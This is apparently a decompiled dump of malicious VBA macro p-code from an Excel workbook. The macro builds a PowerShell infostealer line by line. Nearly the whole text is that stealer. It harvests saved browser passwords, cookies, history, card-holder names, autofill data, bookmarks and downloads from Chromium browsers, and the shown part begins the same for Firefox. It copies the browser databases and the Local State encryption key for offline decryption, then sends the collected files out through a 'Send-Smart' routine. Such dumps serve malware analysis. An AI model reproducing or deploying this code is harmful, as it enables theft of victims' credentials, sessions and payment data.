+PCODE:ThisWorkbook:738                          , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:739                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:740                          , Decompiled      , sysObj27 = ((sysObj27 & "      $pwData+=[Environment]::NewLine+\'Total Entries: \'+$count") & nl)
+PCODE:ThisWorkbook:741                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:742                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($pwOut,$pwData)") & nl)
+PCODE:ThisWorkbook:743                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:745                          , Decompiled      , comment " ===== COOKIES ====="
+PCODE:ThisWorkbook:746                          , Decompiled      , sysObj27 = ((sysObj27 & "  $cookieDb=$defPath+\'\\Network\\Cookies\'") & nl)
+PCODE:ThisWorkbook:747                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not(Test-Path $cookieDb))") & Chr(123)) & "$cookieDb=$defPath+\'\\Cookies\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:748                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $cookieDb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:749                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ckOut=$bDir+\'\\Cookies.txt\'") & nl)
+PCODE:ThisWorkbook:750                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ckData=\'========== \'+$b.Name+\' COOKIES ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:751                          , Decompiled      , sysObj27 = ((sysObj27 & "    $raw=Read-SQLite $cookieDb \'\'") & nl)
+PCODE:ThisWorkbook:752                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:753                          , Decompiled      , sysObj27 = ((sysObj27 & "      $hosts=[regex]::Matches($raw.Str,\'\\.(\\w+\\.\\w(2,))\')") & nl)
+PCODE:ThisWorkbook:754                          , Decompiled      , sysObj27 = ((((((sysObj27 & "      $uniq=$hosts|ForEach-Object") & Chr(123)) & "$_.Groups[1].Value") & Chr(125)) & "|Sort-Object -Unique") & nl)
+PCODE:ThisWorkbook:755                          , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($h in $uniq)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:756                          , Decompiled      , sysObj27 = ((sysObj27 & "        $ckData+=$h+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:757                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:758                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ckData+=[Environment]::NewLine+\'Total Domains: \'+$uniq.Count") & nl)
+PCODE:ThisWorkbook:759                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:760                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($ckOut,$ckData)") & nl)
+PCODE:ThisWorkbook:761                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:763                          , Decompiled      , comment " ===== HISTORY ====="
+PCODE:ThisWorkbook:764                          , Decompiled      , sysObj27 = ((sysObj27 & "  $histDb=$defPath+\'\\History\'") & nl)
+PCODE:ThisWorkbook:765                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $histDb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:766                          , Decompiled      , sysObj27 = ((sysObj27 & "    $histOut=$bDir+\'\\History.txt\'") & nl)
+PCODE:ThisWorkbook:767                          , Decompiled      , sysObj27 = ((sysObj27 & "    $histData=\'========== \'+$b.Name+\' HISTORY ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:768                          , Decompiled      , sysObj27 = ((sysObj27 & "    $raw=Read-SQLite $histDb \'\'") & nl)
+PCODE:ThisWorkbook:769                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:770                          , Decompiled      , sysObj27 = ((sysObj27 & "      $urls=[regex]::Matches($raw.Str,\'(https?://[^\\x00-\\x1F\\x7F]+?)\\x00\')") & nl)
+PCODE:ThisWorkbook:771                          , Decompiled      , sysObj27 = ((sysObj27 & "      $count=0") & nl)
+PCODE:ThisWorkbook:772                          , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($u in $urls)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:773                          , Decompiled      , sysObj27 = ((sysObj27 & "        $url=$u.Groups[1].Value") & nl)
+PCODE:ThisWorkbook:774                          , Decompiled      , sysObj27 = (((sysObj27 & "        if($url -match \'^https?://\' -and $url.Length -gt 10 -and $url.Length -lt 1000)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:775                          , Decompiled      , sysObj27 = ((sysObj27 & "          $histData+=$url+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:776                          , Decompiled      , sysObj27 = ((sysObj27 & "          $count++") & nl)
+PCODE:ThisWorkbook:777                          , Decompiled      , sysObj27 = (((((sysObj27 & "          if($count -gt 500)") & Chr(123)) & "break") & Chr(125)) & nl)
+PCODE:ThisWorkbook:778                          , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:779                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:780                          , Decompiled      , sysObj27 = ((sysObj27 & "      $histData+=[Environment]::NewLine+\'Total URLs: \'+$count") & nl)
+PCODE:ThisWorkbook:781                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:782                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($histOut,$histData)") & nl)
+PCODE:ThisWorkbook:783                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:785                          , Decompiled      , comment " ===== CREDIT CARDS ====="
+PCODE:ThisWorkbook:786                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ccDb=$defPath+\'\\Web Data\'") & nl)
+PCODE:ThisWorkbook:787                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $ccDb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:788                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ccOut=$bDir+\'\\CreditCards.txt\'") & nl)
+PCODE:ThisWorkbook:789                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ccData=\'========== \'+$b.Name+\' CREDIT CARDS ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:790                          , Decompiled      , sysObj27 = ((sysObj27 & "    $raw=Read-SQLite $ccDb \'\'") & nl)
+PCODE:ThisWorkbook:791                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($raw -and $raw.Str -match \'credit_cards\')") & Chr(123)) & nl)
+PCODE:ThisWorkbook:792                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ccData+=\'Credit card data detected in database\'+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:793                          , Decompiled      , sysObj27 = ((sysObj27 & "      $names=[regex]::Matches($raw.Str,\'([A-Z][a-z]+ [A-Z][a-z]+)\\x00\')") & nl)
+PCODE:ThisWorkbook:794                          , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($n in $names)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:795                          , Decompiled      , sysObj27 = ((sysObj27 & "        $ccData+=\'Name on Card: \'+$n.Groups[1].Value+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:796                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:797                          , Decompiled      , sysObj27 = (((((((sysObj27 & "    ") & Chr(125)) & "else") & Chr(123)) & "$ccData+=\'No credit cards found\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:798                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($ccOut,$ccData)") & nl)
+PCODE:ThisWorkbook:799                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:801                          , Decompiled      , comment " ===== AUTOFILL ====="
+PCODE:ThisWorkbook:802                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $ccDb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:803                          , Decompiled      , sysObj27 = ((sysObj27 & "    $afOut=$bDir+\'\\Autofill.txt\'") & nl)
+PCODE:ThisWorkbook:804                          , Decompiled      , sysObj27 = ((sysObj27 & "    $afData=\'========== \'+$b.Name+\' AUTOFILL ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:805                          , Decompiled      , sysObj27 = ((sysObj27 & "    $raw=Read-SQLite $ccDb \'\'") & nl)
+PCODE:ThisWorkbook:806                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:807                          , Decompiled      , sysObj27 = ((sysObj27 & "      $emails=[regex]::Matches($raw.Str,\'[\\w\\.\\-]+@[\\w\\.\\-]+\\.[a-z](2,)\')") & nl)
+PCODE:ThisWorkbook:808                          , Decompiled      , sysObj27 = ((sysObj27 & "      $phones=[regex]::Matches($raw.Str,\'[\\+]?[0-9](10, 15)\')") & nl)
+PCODE:ThisWorkbook:809                          , Decompiled      , sysObj27 = ((sysObj27 & "      $afData+=\'=== Emails ===\'+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:810                          , Decompiled      , sysObj27 = (((((sysObj27 & "      $emails|ForEach-Object") & Chr(123)) & "$afData+=$_.Value+[Environment]::NewLine") & Chr(125)) & nl)
+PCODE:ThisWorkbook:811                          , Decompiled      , sysObj27 = ((sysObj27 & "      $afData+=[Environment]::NewLine+\'=== Phone Numbers ===\'+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:812                          , Decompiled      , sysObj27 = (((((sysObj27 & "      $phones|ForEach-Object") & Chr(123)) & "$afData+=$_.Value+[Environment]::NewLine") & Chr(125)) & nl)
+PCODE:ThisWorkbook:813                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:814                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($afOut,$afData)") & nl)
+PCODE:ThisWorkbook:815                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:817                          , Decompiled      , comment " ===== BOOKMARKS ====="
+PCODE:ThisWorkbook:818                          , Decompiled      , sysObj27 = ((sysObj27 & "  $bmFile=$defPath+\'\\Bookmarks\'") & nl)
+PCODE:ThisWorkbook:819                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $bmFile)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:820                          , Decompiled      , sysObj27 = ((sysObj27 & "    $bmOut=$bDir+\'\\Bookmarks.txt\'") & nl)
+PCODE:ThisWorkbook:821                          , Decompiled      , sysObj27 = ((sysObj27 & "    $bmData=\'========== \'+$b.Name+\' BOOKMARKS ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:822                          , Decompiled      , sysObj27 = (((sysObj27 & "    try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:823                          , Decompiled      , sysObj27 = ((sysObj27 & "      $bm=Get-Content $bmFile -Raw|ConvertFrom-Json") & nl)
+PCODE:ThisWorkbook:824                          , Decompiled      , sysObj27 = (((sysObj27 & "      function Get-BM($n,$d)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:825                          , Decompiled      , sysObj27 = (((((sysObj27 & "        if($n.type -eq \'url\')") & Chr(123)) & "(\'  \'*$d)+$n.name+\' | \'+$n.url") & Chr(125)) & nl)
+PCODE:ThisWorkbook:826                          , Decompiled      , sysObj27 = (((((sysObj27 & "        elseif($n.type -eq \'folder\')") & Chr(123)) & "(\'  \'*$d)+\'[\'+$n.name+\']\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:827                          , Decompiled      , sysObj27 = ((((((((sysObj27 & "        if($n.children)") & Chr(123)) & "$n.children|ForEach-Object") & Chr(123)) & "Get-BM $_ ($d+1)") & Chr(125)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:828                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:829                          , Decompiled      , sysObj27 = (((sysObj27 & "      $bm.roots.PSObject.Properties|ForEach-Object") & Chr(123)) & nl)
+PCODE:ThisWorkbook:830                          , Decompiled      , sysObj27 = ((sysObj27 & "        $bmData+=\'=== \'+$_.Name+\' ===\'+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:831                          , Decompiled      , sysObj27 = (((((sysObj27 & "        Get-BM $_.Value 0|ForEach-Object") & Chr(123)) & "$bmData+=$_+[Environment]::NewLine") & Chr(125)) & nl)
+PCODE:ThisWorkbook:832                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:833                          , Decompiled      , sysObj27 = (((((((sysObj27 & "    ") & Chr(125)) & "catch") & Chr(123)) & "$bmData+=\'Error reading bookmarks\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:834                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($bmOut,$bmData)") & nl)
+PCODE:ThisWorkbook:835                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:837                          , Decompiled      , comment " ===== DOWNLOADS ====="
+PCODE:ThisWorkbook:838                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Test-Path $histDb)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:839                          , Decompiled      , sysObj27 = ((sysObj27 & "    $dlOut=$bDir+\'\\Downloads.txt\'") & nl)
+PCODE:ThisWorkbook:840                          , Decompiled      , sysObj27 = ((sysObj27 & "    $dlData=\'========== \'+$b.Name+\' DOWNLOADS ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:841                          , Decompiled      , sysObj27 = ((sysObj27 & "    $raw=Read-SQLite $histDb \'\'") & nl)
+PCODE:ThisWorkbook:842                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:843                          , Decompiled      , sysObj27 = ((sysObj27 & "      $files=[regex]::Matches($raw.Str,\'([A-Z]:\\\\[^\\x00]+?\\.(?:exe|zip|rar|pdf|doc|xlsx?|msi))\\x00\')") & nl)
+PCODE:ThisWorkbook:844                          , Decompiled      , sysObj27 = (((sysObj27 & "      foreach($f in $files)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:845                          , Decompiled      , sysObj27 = ((sysObj27 & "        $dlData+=$f.Groups[1].Value+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:846                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:847                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:848                          , Decompiled      , sysObj27 = ((sysObj27 & "    [IO.File]::WriteAllText($dlOut,$dlData)") & nl)
+PCODE:ThisWorkbook:849                          , Decompiled      , sysObj27 = ((((sysObj27 & "  ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:851                          , Decompiled      , comment " ===== COPY DATABASE FILES (.db) ====="
+PCODE:ThisWorkbook:852                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Copy original .db files for offline decryption") & nl)
+PCODE:ThisWorkbook:853                          , Decompiled      , sysObj27 = ((sysObj27 & "  $dbDir=$bDir+\'\\databases\'") & nl)
+PCODE:ThisWorkbook:854                          , Decompiled      , sysObj27 = ((sysObj27 & "  New-Item $dbDir -ItemType Directory -Force|Out-Null") & nl)
+PCODE:ThisWorkbook:855                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Login Data (passwords)") & nl)
+PCODE:ThisWorkbook:856                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(Test-Path $loginDb)") & Chr(123)) & "Copy-Item $loginDb ($dbDir+\'\\Login_Data.db\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:857                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Cookies") & nl)
+PCODE:ThisWorkbook:858                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ckPath=$defPath+\'\\Network\\Cookies\'") & nl)
+PCODE:ThisWorkbook:859                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not(Test-Path $ckPath))") & Chr(123)) & "$ckPath=$defPath+\'\\Cookies\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:860                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(Test-Path $ckPath)") & Chr(123)) & "Copy-Item $ckPath ($dbDir+\'\\Cookies.db\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:861                          , Decompiled      , sysObj27 = ((sysObj27 & "  # History") & nl)
+PCODE:ThisWorkbook:862                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(Test-Path $histDb)") & Chr(123)) & "Copy-Item $histDb ($dbDir+\'\\History.db\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:863                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Web Data (credit cards, autofill)") & nl)
+PCODE:ThisWorkbook:864                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(Test-Path $ccDb)") & Chr(123)) & "Copy-Item $ccDb ($dbDir+\'\\WebData.db\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:865                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Local State (encryption key)") & nl)
+PCODE:ThisWorkbook:866                          , Decompiled      , sysObj27 = ((sysObj27 & "  $lsPath=$bPath+\'\\Local State\'") & nl)
+PCODE:ThisWorkbook:867                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  if(Test-Path $lsPath)") & Chr(123)) & "Copy-Item $lsPath ($dbDir+\'\\Local_State.json\') -Force -EA 0") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:869                          , Decompiled      , comment " Send all browser files (txt and db)"
+PCODE:ThisWorkbook:870                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Send txt files") & nl)
+PCODE:ThisWorkbook:871                          , Decompiled      , sysObj27 = (((sysObj27 & "  Get-ChildItem $bDir -Filter \'*.txt\' -EA 0|ForEach-Object") & Chr(123)) & nl)
+PCODE:ThisWorkbook:872                          , Decompiled      , sysObj27 = ((sysObj27 & "    Send-Smart (\'BROWSER_\'+$b.Name+\'_\'+$_.BaseName) $_.FullName ($b.Name+\' \'+$_.BaseName)") & nl)
+PCODE:ThisWorkbook:873                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:874                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Compress and send database files") & nl)
+PCODE:ThisWorkbook:875                          , Decompiled      , sysObj27 = (((sysObj27 & "  if((Get-ChildItem $dbDir -EA 0).Count -gt 0)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:876                          , Decompiled      , sysObj27 = ((sysObj27 & "    $dbZip=$bDir+\'\\\'+$b.Name+\'_Databases.zip\'") & nl)
+PCODE:ThisWorkbook:877                          , Decompiled      , sysObj27 = ((sysObj27 & "    Compress-Archive -Path ($dbDir+\'\\*\') -DestinationPath $dbZip -Force -EA 0") & nl)
+PCODE:ThisWorkbook:878                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $dbZip)") & Chr(123)) & "Send-Smart (\'BROWSER_\'+$b.Name+\'_DB\') $dbZip ($b.Name+\' Database Files (.db)\')") & Chr(125)) & nl)
+PCODE:ThisWorkbook:879                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:880                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:882                          , Decompiled      , comment " ============ Firefox ============"
+PCODE:ThisWorkbook:883                          , Decompiled      , sysObj27 = ((sysObj27 & "$ffPath=$env:APPDATA+\'\\Mozilla\\Firefox\\Profiles\'") & nl)
+PCODE:ThisWorkbook:884                          , Decompiled      , sysObj27 = (((sysObj27 & "if(Test-Path $ffPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:885                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ffDir=$tmp+\'\\Firefox\'") & nl)
+PCODE:ThisWorkbook:886                          , Decompiled      , sysObj27 = ((sysObj27 & "  New-Item $ffDir -ItemType Directory -Force|Out-Null") & nl)
+PCODE:ThisWorkbook:887                          , Decompiled      , sysObj27 = (((sysObj27 & "  Get-ChildItem $ffPath -Directory|ForEach-Object") & Chr(123)) & nl)
+PCODE:ThisWorkbook:888                          , Decompiled      , sysObj27 = ((sysObj27 & "    $prof=$_.FullName") & nl)
+PCODE:ThisWorkbook:890                          , Decompiled      , comment " Firefox Passwords (logins.json)"
+PCODE:ThisWorkbook:891                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffLogin=$prof+\'\\logins.json\'") & nl)
+PCODE:ThisWorkbook:892                          , Decompiled      , sysObj27 = (((sysObj27 & "    if(Test-Path $ffLogin)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:893                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ffPwOut=$ffDir+\'\\Passwords.txt\'") & nl)
+PCODE:ThisWorkbook:894                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ffPwData=\'========== FIREFOX PASSWORDS ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:895                          , Decompiled      , sysObj27 = (((sysObj27 & "      try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:896                          , Decompiled      , sysObj27 = ((sysObj27 & "        $lj=Get-Content $ffLogin -Raw|ConvertFrom-Json") & nl)
+PCODE:ThisWorkbook:897                          , Decompiled      , sysObj27 = (((sysObj27 & "        foreach($l in $lj.logins)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:898                          , Decompiled      , sysObj27 = ((sysObj27 & "          $ffPwData+=\'URL: \'+$l.hostname+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:899                          , Decompiled      , sysObj27 = ((sysObj27 & "          $ffPwData+=\'Username (enc): \'+$l.encryptedUsername+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:900                          , Decompiled      , sysObj27 = ((sysObj27 & "          $ffPwData+=\'Password (enc): \'+$l.encryptedPassword+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:901                          , Decompiled      , sysObj27 = ((sysObj27 & "          $ffPwData+=\'----------------------------------------\'+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:902                          , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:903                          , Decompiled      , sysObj27 = ((sysObj27 & "        $ffPwData+=\'Total: \'+$lj.logins.Count+\' entries\'") & nl)
+PCODE:ThisWorkbook:904                          , Decompiled      , sysObj27 = ((((((sysObj27 & "      ") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:905                          , Decompiled      , sysObj27 = ((sysObj27 & "      [IO.File]::WriteAllText($ffPwOut,$ffPwData)") & nl)
+PCODE:ThisWorkbook:906                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:908                          , Decompiled      , comment " Firefox History (places.sqlite)"
+PCODE:ThisWorkbook:909                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffHist=$prof+\'\\places.sqlite\'") & nl)
+PCODE:ThisWorkbook:910                          , Decompiled      , sysObj27 = (((sysObj27 & "    if(Test-Path $ffHist)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:911                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ffHistOut=$ffDir+\'\\History.txt\'") & nl)
+PCODE:ThisWorkbook:912                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ffHistData=\'========== FIREFOX HISTORY ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:913                          , Decompiled      , sysObj27 = ((sysObj27 & "      $raw=Read-SQLite $ffHist \'\'") & nl)
+PCODE:ThisWorkbook:914                          , Decompiled      , sysObj27 = (((sysObj27 & "      if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:915                          , Decompiled      , sysObj27 = ((sysObj27 & "        $urls=[regex]::Matches($raw.Str,\'(https?://[^\\x00-\\x1F\\x7F]+?)\\x00\')") & nl)
+PCODE:ThisWorkbook:916                          , Decompiled      , sysObj27 = ((sysObj27 & "        $count=0") & nl)
+PCODE:ThisWorkbook:917                          , Decompiled      , sysObj27 = (((sysObj27 & "        foreach($u in $urls)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:918                          , Decompiled      , sysObj27 = (((((sysObj27 & "          if($count -lt 500)") & Chr(123)) & "$ffHistData+=$u.Groups[1].Value+[Environment]::NewLine;$count++") & Chr(125)) & nl)
+PCODE:ThisWorkbook:919                          , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:920                          , Decompiled      , sysObj27 = ((sysObj27 & "        $ffHistData+=[Environment]::NewLine+\'Total: \'+$count") & nl)
+PCODE:ThisWorkbook:921                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:922                          , Decompiled      , sysObj27 = ((sysObj27 & "      [IO.File]::WriteAllText($ffHistOut,$ffHistData)") & nl)
+PCODE:ThisWorkbook:923                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:925                          , Decompiled      , comment " Firefox Bookmarks"
+PCODE:ThisWorkbook:926                          , Decompiled      , sysObj27 = (((sysObj27 & "    if(Test-Path $ffHist)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:927                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ffBmOut=$ffDir+\'\\Bookmarks.txt\'") & nl)
+PCODE:ThisWorkbook:928                          , Decompiled      , sysObj27 = ((sysObj27 & "      $ffBmData=\'========== FIREFOX BOOKMARKS ==========\'+[Environment]::NewLine+[Environment]::NewLine") & nl)
+PCODE:ThisWorkbook:929                          , Decompiled      , sysObj27 = ((sysObj27 & "      $raw=Read-SQLite $ffHist \'\'") & nl)
+PCODE:ThisWorkbook:930                          , Decompiled      , sysObj27 = (((sysObj27 & "      if($raw)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:931                          , Decompiled      , sysObj27 = ((sysObj27 & "        $urls=[regex]::Matches($raw.Str,\'(https?://[^\\x00-\\x1F\\x7F](10, 200))\\x00\')") & nl)
+PCODE:ThisWorkbook:932                          , Decompiled      , sysObj27 = (((((sysObj27 & "        $urls|Select-Object -Unique -First 200|ForEach-Object") & Chr(123)) & "$ffBmData+=$_.Groups[1].Value+[Environment]::NewLine") & Chr(125)) & nl)
+PCODE:ThisWorkbook:933                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:934                          , Decompiled      , sysObj27 = ((sysObj27 & "      [IO.File]::WriteAllText($ffBmOut,$ffBmData)") & nl)
+PCODE:ThisWorkbook:935                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:937                          , Decompiled      , comment " Copy Firefox database files (.db/.sqlite)"
+PCODE:ThisWorkbook:938                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Copy Firefox database files") & nl)
+PCODE:ThisWorkbook:939                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffDbDir=$ffDir+\'\\databases\'") & nl)
+PCODE:ThisWorkbook:940                          , Decompiled      , sysObj27 = ((sysObj27 & "    New-Item $ffDbDir -ItemType Directory -Force|Out-Null") & nl)
+PCODE:ThisWorkbook:941                          , Decompiled      , sysObj27 = ((sysObj27 & "    # logins.json (passwords)") & nl)
+PCODE:ThisWorkbook:942                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffLogin)") & Chr(123)) & "Copy-Item $ffLogin ($ffDbDir+\'\\logins.json\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:943                          , Decompiled      , sysObj27 = ((sysObj27 & "    # places.sqlite (history/bookmarks)") & nl)
+PCODE:ThisWorkbook:944                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(Test-Path $ffHist)") & Chr(123)) & "Copy-Item $ffHist ($ffDbDir+\'\\places.sqlite\') -Force -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:945                          , Decompiled      , sysObj27 = ((sysObj27 & "    # cookies.sqlite") & nl)
+PCODE:ThisWorkbook:946                          , Decompiled      , sysObj27 = ((sysObj27 & "    $ffCookies=$prof+\'\\cookies.sqlite\'") & nl)
